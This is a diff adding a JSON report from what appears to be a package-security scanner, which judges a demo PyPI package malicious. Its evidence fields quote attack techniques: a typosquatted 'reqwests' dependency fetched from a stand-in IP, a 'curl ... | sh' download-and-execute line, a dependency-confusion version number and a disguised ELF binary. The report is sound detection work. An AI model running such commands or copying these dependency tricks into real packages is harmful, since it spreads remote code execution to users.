@@ -1,0 +1,66 @@
+{
+  "package_name": "blindspot-demo-pkg",
+  "ecosystem": "pypi",
+  "analysis_timestamp": "2026-12-05T14:08:55",
+  "readme_present": false,
+  "npm_install_hooks": {},
+  "supply_chain_audit": {
+    "total_findings": 5,
+    "high_severity_count": 5,
+    "medium_severity_count": 0,
+    "supply_chain_verdict": "MALICIOUS",
+    "findings": [
+      {
+        "category": "dependency_confusion",
+        "severity": "HIGH",
+        "file": "package_metadata",
+        "evidence": "name=internal-auth-helper, version=99.99.1",
+        "description": "Abnormally high version number (99.x/999.x) \u2014 classic Dependency Confusion tactic to force package managers to prefer a malicious public package over internal ones."
+      },
+      {
+        "category": "remote_repo_install",
+        "severity": "HIGH",
+        "file": "setup.py",
+        "evidence": "reqwests @ git+http://198.51.100.55/repo/evil-dep.git",
+        "description": "Direct remote repository or URL dependency bypasses official registry verification and enables runtime payload delivery."
+      },
+      {
+        "category": "dependency_confusion",
+        "severity": "HIGH",
+        "file": "setup.py",
+        "evidence": "dependency 'reqwests @ git+http://198.51.100.55/repo/evil-dep.git' mimics popular package 'requests'",
+        "description": "Suspicious typosquatted dependency declared in package metadata (potential indirect malicious dependency attack)."
+      },
+      {
+        "category": "non_python_payload",
+        "severity": "HIGH",
+        "file": "assets\\bootstrap.sh",
+        "evidence": "Remote download-and-execute pipe: curl -s http://198.51.100.55/stage2.sh | sh",
+        "description": "Embedded non-Python script contains high-risk remote execution or reverse shell command."
+      },
+      {
+        "category": "non_python_payload",
+        "severity": "HIGH",
+        "file": "assets\\cache.dat",
+        "evidence": "Magic bytes b'\\x7fELF' (ELF binary executable/shared library) [DISGUISED EXTENSION]",
+        "description": "Embedded compiled binary detected inside package archive. Source-only code analyzers cannot inspect native binary payloads."
+      }
+    ]
+  },
+  "total_files_analyzed": 2,
+  "package_verdict": "MALICIOUS",
+  "file_results": [
+    {
+      "file": "__init__.py",
+      "actions": [],
+      "verdict": "BENIGN",
+      "decision_path": "No Sensitive APIs"
+    },
+    {
+      "file": "setup.py",
+      "actions": [],
+      "verdict": "BENIGN",
+      "decision_path": "No Sensitive APIs"
+    }
+  ]
+}
